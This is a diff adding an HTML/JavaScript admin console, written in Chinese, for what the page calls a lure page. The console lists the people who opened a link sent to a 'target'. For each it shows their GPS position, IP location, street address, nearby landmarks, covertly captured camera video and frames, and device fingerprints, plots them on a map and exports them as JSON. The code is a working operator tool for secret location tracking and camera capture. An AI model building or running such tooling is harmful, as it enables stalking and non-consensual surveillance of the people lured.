@@ -1,0 +1,220 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>后台 · 定位与画面回收</title>
+<style>
+  :root{--bg:#0e1116;--panel:#151b23;--line:#232c38;--txt:#e6edf3;--dim:#8b98a5;--acc:#3b82f6;--ok:#22c55e;--warn:#f59e0b}
+  *{box-sizing:border-box}
+  body{margin:0;background:var(--bg);color:var(--txt);font:14px/1.55 -apple-system,BlinkMacSystemFont,"PingFang SC","Helvetica Neue",Arial,sans-serif}
+  header{display:flex;align-items:center;gap:12px;padding:12px 16px;border-bottom:1px solid var(--line);position:sticky;top:0;background:rgba(14,17,22,.92);backdrop-filter:blur(8px);z-index:5;flex-wrap:wrap}
+  .logo{font-weight:700;letter-spacing:.5px}
+  .stat{display:flex;gap:14px;font-size:12px;color:var(--dim);flex-wrap:wrap}
+  .stat b{color:var(--txt);font-variant-numeric:tabular-nums}
+  .grow{flex:1}
+  input,button{font:inherit}
+  .tk{background:#0b0f14;border:1px solid var(--line);color:var(--txt);border-radius:8px;padding:7px 10px;width:190px}
+  button{background:#1d2632;border:1px solid var(--line);color:var(--txt);border-radius:8px;padding:7px 12px;cursor:pointer}
+  button:hover{border-color:#33465e}
+  button.primary{background:var(--acc);border-color:var(--acc);color:#fff}
+  main{display:grid;grid-template-columns:minmax(340px,1fr) minmax(380px,1.1fr);gap:14px;padding:14px}
+  @media(max-width:900px){main{grid-template-columns:1fr}}
+  #map{height:420px;border-radius:12px;border:1px solid var(--line);background:#0b0f14}
+  .list{display:flex;flex-direction:column;gap:10px;max-height:calc(100vh - 130px);overflow:auto;padding-right:2px}
+  .item{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:12px;display:flex;flex-direction:column;gap:8px}
+  .row1{display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+  .badge{font-size:11px;padding:2px 7px;border-radius:999px;border:1px solid var(--line);color:var(--dim)}
+  .badge.ok{color:#86efac;border-color:#1d4a2e;background:#0f2418}
+  .badge.warn{color:#fcd34d;border-color:#4a3a12;background:#211a09}
+  .addr{font-size:15px;font-weight:600;line-height:1.45}
+  .mono{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:12px;color:var(--dim);word-break:break-all}
+  video{width:100%;border-radius:10px;background:#000;max-height:260px}
+  .frames{display:flex;gap:6px;flex-wrap:wrap}
+  .frames img{width:78px;height:58px;object-fit:cover;border-radius:6px;border:1px solid var(--line)}
+  .kv{display:grid;grid-template-columns:64px 1fr;gap:2px 8px;font-size:12px;color:var(--dim)}
+  .kv span:nth-child(2){color:#c9d5e1;word-break:break-all}
+  .empty{color:var(--dim);text-align:center;padding:40px 10px}
+  a.link{color:#93c5fd;text-decoration:none;font-size:12px}
+  .tool{display:flex;gap:8px;align-items:center;flex-wrap:wrap}
+  .pill{font-size:11px;color:#93c5fd;background:#0f1d33;border:1px solid #1e3a5f;border-radius:999px;padding:2px 7px}
+</style>
+</head>
+<body>
+<header>
+  <div class="logo">定位 / 画面 回收台</div>
+  <div class="stat">
+    <div>记录 <b id="c-all">0</b></div>
+    <div>含画面 <b id="c-vid">0</b></div>
+    <div>高精定位 <b id="c-gps">0</b></div>
+    <div>仅 IP <b id="c-ip">0</b></div>
+  </div>
+  <div class="grow"></div>
+  <input class="tk" id="tk" placeholder="admin token">
+  <button class="primary" id="load">加载</button>
+  <button id="auto">自动刷新：关</button>
+  <button id="exp">导出 JSON</button>
+</header>
+
+<main>
+  <div class="list" id="list"><div class="empty">输入 token 后点「加载」</div></div>
+  <div>
+    <div id="map"></div>
+    <div class="mono" style="margin-top:8px" id="maphint"></div>
+  </div>
+</main>
+
+<script src="./conf.js"></script><script>var BASE=(window.__BACKEND__||"").replace(/\/+$/,"");</script>
+<script>
+(function(){
+  var CFG = window.__CFG__ || {};
+  var $ = function(id){ return document.getElementById(id); };
+  var RECS = [], TOKEN = '', map = null, markers = [], timer = null;
+
+  var qs = new URLSearchParams(location.search);
+  TOKEN = qs.get('token') || localStorage.getItem('sd_token') || '';
+  $('tk').value = TOKEN;
+
+  function fmt(t){
+    var d = new Date(t);
+    var p = function(n){ return (n<10?'0':'')+n; };
+    return d.getFullYear()+'-'+p(d.getMonth()+1)+'-'+p(d.getDate())+' '+p(d.getHours())+':'+p(d.getMinutes())+':'+p(d.getSeconds());
+  }
+  function accText(rec){
+    if(rec.geo){
+      var a = rec.geo.acc!=null ? ('±'+Math.round(rec.geo.acc)+'m') : '未知精度';
+      return {t:'GPS '+a, cls: rec.geo.acc!=null && rec.geo.acc<80 ? 'ok':'warn'};
+    }
+    if(rec.ipGeo && rec.ipGeo.ok) return {t:'IP '+((rec.ipGeo.city||rec.ipGeo.province)||'归属地')+' 级', cls:'warn'};
+    return {t:'无定位', cls:''};
+  }
+  function addrOf(rec){
+    if(rec.regeo && rec.regeo.address) return rec.regeo.address;
+    if(rec.ipGeo && rec.ipGeo.ok) return (rec.ipGeo.province||'')+(rec.ipGeo.city||'');
+    return '未知位置';
+  }
+  function esc(s){ return String(s==null?'':s).replace(/[&<>"]/g, function(c){ return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c]; }); }
+
+  function render(){
+    var all = RECS.length;
+    var vid = RECS.filter(function(r){ return r.video || (r.frames&&r.frames.length); }).length;
+    var gps = RECS.filter(function(r){ return !!r.geo; }).length;
+    $('c-all').textContent = all; $('c-vid').textContent = vid;
+    $('c-gps').textContent = gps; $('c-ip').textContent = all-gps;
+
+    var el = $('list');
+    if(!RECS.length){ el.innerHTML = '<div class="empty">还没有数据。把诱饵页链接发给目标，打开即会记录。</div>'; return; }
+    el.innerHTML = RECS.map(function(r, i){
+      var a = accText(r);
+      var g = r.geo;
+      var rg = r.regeo || {};
+      var ipo = r.ipGeo || {};
+      var coords = g ? (g.lat.toFixed(6)+', '+g.lng.toFixed(6)) : (ipo.center ? (ipo.center.lat.toFixed(4)+', '+ipo.center.lng.toFixed(4)+'（IP 估算）') : '—');
+      var media = '';
+      if(r.video) media = '<video controls preload="metadata" src="'+BASE+'/media/'+esc(r.video)+'?token='+encodeURIComponent(TOKEN)+'"></video>';
+      var fr = (r.frames||[]).map(function(f){
+        return '<a href="'+BASE+'/media/'+esc(f)+'?token='+encodeURIComponent(TOKEN)+'" target="_blank"><img src="'+BASE+'/media/'+esc(f)+'?token='+encodeURIComponent(TOKEN)+'"></a>';
+      }).join('');
+      var poi = (rg.pois||[]).map(function(p){ return esc(p.name); }).join(' / ');
+      var f = r.fp || {};
+      return '<div class="item">'
+        + '<div class="row1">'
+          + '<span class="badge '+(r.kind==='capture'?'ok':'')+'">'+(r.kind==='capture'?'画面':'仅访问')+'</span>'
+          + '<span class="mono">'+fmt(r.at)+'</span>'
+          + '<span class="pill">'+esc(a.t)+'</span>'
+          + '<span class="mono">'+esc(r.ip)+'</span>'
+        + '</div>'
+        + '<div class="addr">'+esc(addrOf(r))+'</div>'
+        + (poi ? '<div class="mono">POI：'+poi+(rg.district?(' · '+esc(rg.district)):'')+'</div>' : '')
+        + '<div class="mono">坐标：'+esc(coords)+'</div>'
+        + media + (fr ? '<div class="frames">'+fr+'</div>' : '')
+        + (r.videoSize ? '<div class="mono">视频 '+(r.videoSize/1024).toFixed(0)+' KB</div>' : '')
+        + '<div class="kv">'
+          + '<div>设备</div><div>'+esc(f.mobile?'移动端':'桌面')+' · '+esc(f.screen||'')+' · '+esc(f.tz||'')+' · cores '+esc(f.cores||'')+'</div>'
+          + '<div>机型</div><div>'+esc(f.model||'')+'</div>'
+          + '<div>UA</div><div>'+esc(r.ua||'')+'</div>'
+          + (f.gpu ? '<div>GPU</div><div>'+esc(f.gpu)+'</div>' : '')
+          + (r.dwellMs ? '<div>停留</div><div>'+(r.dwellMs/1000).toFixed(1)+'s</div>' : '')
+        + '</div>'
+        + '<div class="tool">'
+          + (g ? '<a class="link" target="_blank" href="https://uri.amap.com/marker?position='+g.lng+','+g.lat+'&name='+encodeURIComponent(addrOf(r))+'">高德打开</a>' : '')
+          + '<a class="link" target="_blank" href="https://www.amap.com/regeo?lng='+(g?g.lng:(ipo.center?ipo.center.lng:''))+'&lat='+(g?g.lat:(ipo.center?ipo.center.lat:''))+'">逆地理</a>'
+          + '<button data-del="'+esc(r.id)+'">删除</button>'
+        + '</div>'
+      + '</div>';
+    }).join('');
+
+    Array.prototype.forEach.call(el.querySelectorAll('[data-del]'), function(b){
+      b.onclick = function(){
+        if(!confirm('删除这条记录？')) return;
+        fetch(BASE+'/api/delete?token='+encodeURIComponent(TOKEN), {method:'POST',
+          headers:{'Content-Type':'application/json'}, body:JSON.stringify({id:b.getAttribute('data-del')})})
+          .then(function(){ load(); });
+      };
+    });
+
+    drawMap();
+  }
+
+  /* ---- 高德地图（有 JS Key 才画） ---- */
+  function drawMap(){
+    if(!CFG.jsKey){
+      $('maphint').textContent = '未配置高德 JS Key（config.json 的 amapJsKey），地图不可用；记录里仍有点坐标与「高德打开」链接。';
+      return;
+    }
+    var pts = RECS.filter(function(r){ return r.geo || (r.ipGeo&&r.ipGeo.center); });
+    if(!pts.length) return;
+    if(!map){
+      map = new AMap.Map('map', {zoom: 11, center: [pts[0].geo?pts[0].geo.lng:pts[0].ipGeo.center.lng, pts[0].geo?pts[0].geo.lat:pts[0].ipGeo.center.lat], mapStyle:'amap://styles/dark'});
+    }
+    markers.forEach(function(m){ m.setMap && m.setMap(null); });
+    markers = [];
+    pts.forEach(function(r){
+      var lng = r.geo?r.geo.lng:r.ipGeo.center.lng, lat = r.geo?r.geo.lat:r.ipGeo.center.lat;
+      var m = new AMap.Marker({position:[lng,lat], title:addrOf(r)});
+      m.on && m.on('click', function(){ info(r); });
+      m.setMap(map); markers.push(m);
+    });
+    if(pts.length) map.setFitView(markers);
+    $('maphint').textContent = '地图标记 '+pts.length+' 个点：蓝色为 GPS 定位，灰色为 IP 估算。';
+  }
+  function info(r){
+    var w = new AMap.InfoWindow({content: '<div style="color:#111;font-size:12px;line-height:1.6">'
+      + '<b>'+esc(addrOf(r))+'</b><br>'+esc(r.ip)+'<br>'+fmt(r.at)+'</div>', offset: new AMap.Pixel(0,-28)});
+    var lng = r.geo?r.geo.lng:r.ipGeo.center.lng, lat = r.geo?r.geo.lat:r.ipGeo.center.lat;
+    w.open(map, [lng,lat]);
+  }
+
+  /* ---- 拉数据 ---- */
+  function load(){
+    TOKEN = $('tk').value.trim() || TOKEN;
+    if(!TOKEN){ alert('需要 admin token（启动日志里有）'); return; }
+    localStorage.setItem('sd_token', TOKEN);
+    fetch(BASE+'/api/records?token='+encodeURIComponent(TOKEN)).then(function(r){ return r.json(); }).then(function(j){
+      if(!j.ok){ $('list').innerHTML = '<div class="empty">token 不对或已失效</div>'; return; }
+      RECS = j.records || [];
+      render();
+    }).catch(function(){ $('list').innerHTML = '<div class="empty">请求失败</div>'; });
+  }
+
+  $('load').onclick = load;
+  $('exp').onclick = function(){ location.href = BASE+'/api/export?token='+encodeURIComponent($('tk').value.trim()); };
+  $('auto').onclick = function(){
+    if(timer){ clearInterval(timer); timer=null; this.textContent='自动刷新：关'; return; }
+    timer = setInterval(load, 10000); this.textContent='自动刷新：开（10s）'; load();
+  };
+
+  // 注入高德 JS API
+  if(CFG.jsKey){
+    if(CFG.security) window._AMapSecurityConfig = { securityJsCode: CFG.security };
+    var s = document.createElement('script');
+    s.src = 'https://webapi.amap.com/maps?v=2.0&key='+encodeURIComponent(CFG.jsKey);
+    s.onload = function(){ if(RECS.length) render(); };
+    document.head.appendChild(s);
+  }
+
+  if(TOKEN) load();
+})();
+</script>
+</body>
+</html>
